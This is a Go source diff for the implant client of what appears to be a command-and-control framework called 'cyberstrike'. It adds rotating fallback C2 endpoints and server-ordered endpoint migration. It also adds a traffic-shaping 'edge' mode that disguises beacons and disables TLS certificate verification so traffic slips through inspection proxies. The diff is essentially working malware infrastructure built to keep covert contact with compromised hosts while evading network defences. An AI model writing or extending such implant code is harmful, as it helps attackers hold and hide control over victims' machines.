@@ -3,10 +3,12 @@ package main
 import (
 	"bytes"
 	"context"
+	"crypto/tls"
 	"errors"
 	"fmt"
 	"io"
 	"net/http"
+	"sort"
 	"strings"
 	"time"
 
@@ -16,16 +18,29 @@ import (
 	pb "github.com/cyberstrike/cyberstrike/gen/go/cyberstrike/v1"
 	"github.com/cyberstrike/cyberstrike/internal/noisechan"
 	"github.com/cyberstrike/cyberstrike/internal/provision"
+	"github.com/cyberstrike/cyberstrike/internal/shaping"
 	"github.com/cyberstrike/cyberstrike/internal/wire"
 )
 
 var errTransportLost = errors.New("implant: transport lost")
+
+type endpointState struct {
+	URL       string
+	Transport string
+	Priority  uint32
+}
 
 type implantClient struct {
 	cfg        provision.ImplantConfig
 	http       *http.Client
 	static     noise.DHKey
 	peerStatic []byte
+
+	endpoints      []endpointState
+	endpointIdx    int
+	edgeKey        []byte
+	profile        *shaping.Profile
+	profileVersion uint32
 
 	send        *noise.CipherState
 	recv        *noise.CipherState
@@ -49,11 +64,100 @@ func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
 	if static.Public == nil || len(static.Public) != 32 {
 		return nil, errors.New("implant: derived static public key is invalid")
 	}
-	return &implantClient{
-		cfg: cfg, http: &http.Client{Timeout: 20 * time.Second},
+	c := &implantClient{
+		cfg: cfg,
+		http: &http.Client{
+			Timeout: 20 * time.Second,
+			Transport: &http.Transport{
+				Proxy: http.ProxyFromEnvironment,
+				// Outer TLS is only the disposable carrier; the real
+				// authentication boundary is L2 Noise_IK. Do not pin the
+				// outer certificate so SSL-inspection proxies remain usable.
+				TLSClientConfig:   &tls.Config{InsecureSkipVerify: true},
+				ForceAttemptHTTP2: true,
+			},
+		},
 		static: static, peerStatic: peer,
 		sleepSec: cfg.SleepSec, jitterPct: cfg.JitterPct,
-	}, nil
+	}
+	if len(cfg.Endpoints) > 0 {
+		for _, ep := range cfg.Endpoints {
+			c.endpoints = append(c.endpoints, endpointState{URL: strings.TrimRight(ep.URL, "/"), Transport: ep.Transport, Priority: ep.Priority})
+		}
+	} else {
+		transport := "http"
+		if cfg.Edge != nil {
+			transport = "edge"
+		}
+		c.endpoints = []endpointState{{URL: strings.TrimRight(cfg.ServerURL, "/"), Transport: transport}}
+	}
+	sort.SliceStable(c.endpoints, func(i, j int) bool { return c.endpoints[i].Priority < c.endpoints[j].Priority })
+	if cfg.Edge != nil {
+		key, err := cfg.EdgeGateKey()
+		if err != nil {
+			return nil, err
+		}
+		c.edgeKey = key
+		if len(cfg.Edge.Profiles) == 0 {
+			return nil, errors.New("implant: edge config has no profiles")
+		}
+		p := cfg.Edge.Profiles[0]
+		if err := p.Spec.Normalize(); err != nil {
+			return nil, fmt.Errorf("implant: edge profile: %w", err)
+		}
+		c.profile = &p.Spec
+		c.profileVersion = p.Version
+	}
+	return c, nil
+}
+
+func (c *implantClient) currentEndpoint() endpointState {
+	if len(c.endpoints) == 0 {
+		return endpointState{URL: strings.TrimRight(c.cfg.ServerURL, "/"), Transport: "http"}
+	}
+	if c.endpointIdx < 0 || c.endpointIdx >= len(c.endpoints) {
+		c.endpointIdx = 0
+	}
+	return c.endpoints[c.endpointIdx]
+}
+
+func (c *implantClient) rotateEndpoint() {
+	if len(c.endpoints) > 1 {
+		c.endpointIdx = (c.endpointIdx + 1) % len(c.endpoints)
+	}
+}
+
+// SetEndpoints applies a ControlMessage.UpdateEndpoints migration order.
+func (c *implantClient) SetEndpoints(candidates []*pb.EndpointCandidate) {
+	now := time.Now().UTC()
+	var next []endpointState
+	for _, ep := range candidates {
+		uri := strings.TrimRight(strings.TrimSpace(ep.GetUri()), "/")
+		if uri == "" {
+			continue
+		}
+		if ts := ep.GetNotBefore(); ts != nil && now.Before(ts.AsTime()) {
+			continue
+		}
+		if ts := ep.GetExpiresAt(); ts != nil && !ts.AsTime().IsZero() && now.After(ts.AsTime()) {
+			continue
+		}
+		transport := ep.GetTransport()
+		if transport == "" {
+			if c.profile != nil {
+				transport = "edge"
+			} else {
+				transport = "http"
+			}
+		}
+		next = append(next, endpointState{URL: uri, Transport: transport, Priority: ep.GetPriority()})
+	}
+	if len(next) == 0 {
+		return
+	}
+	sort.SliceStable(next, func(i, j int) bool { return next[i].Priority < next[j].Priority })
+	c.endpoints = next
+	c.endpointIdx = 0
 }
 
 func (c *implantClient) resetTransport() {
@@ -62,16 +166,14 @@ func (c *implantClient) resetTransport() {
 	c.sendSeq, c.lastRecvSeq = 0, 0
 }
 
-func (c *implantClient) endpoint(path string) string {
-	return strings.TrimRight(c.cfg.ServerURL, "/") + path
-}
-
-func (c *implantClient) post(ctx context.Context, path string, body []byte, header map[string]string) ([]byte, int, error) {
-	req, err := http.NewRequestWithContext(ctx, http.MethodPost, c.endpoint(path), bytes.NewReader(body))
+func (c *implantClient) postRaw(ctx context.Context, method, urlStr, host string, header map[string]string, body []byte) ([]byte, int, error) {
+	req, err := http.NewRequestWithContext(ctx, method, urlStr, bytes.NewReader(body))
 	if err != nil {
 		return nil, 0, err
 	}
-	req.Header.Set("Content-Type", "application/x-protobuf")
+	if host != "" {
+		req.Host = host
+	}
 	for k, v := range header {
 		req.Header.Set(k, v)
 	}
@@ -85,6 +187,46 @@ func (c *implantClient) post(ctx context.Context, path string, body []byte, head
 		return nil, resp.StatusCode, err
 	}
 	return data, resp.StatusCode, nil
+}
+
+func (c *implantClient) post(ctx context.Context, path string, body []byte, header map[string]string) ([]byte, int, error) {
+	ep := c.currentEndpoint()
+	edgeMode := c.profile != nil && (ep.Transport == "" || ep.Transport == "edge")
+	if edgeMode {
+		shaped, err := shaping.EncodeRequest(*c.profile, c.edgeKey, c.cfg.ListenerID, c.profileVersion, body, time.Now().UTC())
+		if err != nil {
+			return nil, 0, err
+		}
+		for k, v := range header {
+			shaped.Header[k] = v
+		}
+		urlStr := ep.URL + shaped.Path
+		if shaped.Query != "" {
+			urlStr += "?" + shaped.Query
+		}
+		data, status, err := c.postRaw(ctx, shaped.Method, urlStr, shaped.Host, shaped.Header, shaped.Body)
+		if err != nil {
+			c.rotateEndpoint()
+			return nil, 0, fmt.Errorf("implant: edge post: %w", err)
+		}
+		if status < 200 || status >= 300 {
+			c.rotateEndpoint()
+			return nil, status, fmt.Errorf("implant: edge response status %d", status)
+		}
+		decoded, err := shaping.DecodeResponsePayload(*c.profile, data)
+		if err != nil {
+			c.rotateEndpoint()
+			return nil, status, fmt.Errorf("implant: invalid shaped response: %w", err)
+		}
+		return decoded, status, nil
+	}
+	urlStr := ep.URL + path
+	data, status, err := c.postRaw(ctx, http.MethodPost, urlStr, "", header, body)
+	if err != nil {
+		c.rotateEndpoint()
+		return nil, 0, err
+	}
+	return data, status, nil
 }
 
 func (c *implantClient) handshake(ctx context.Context) error {
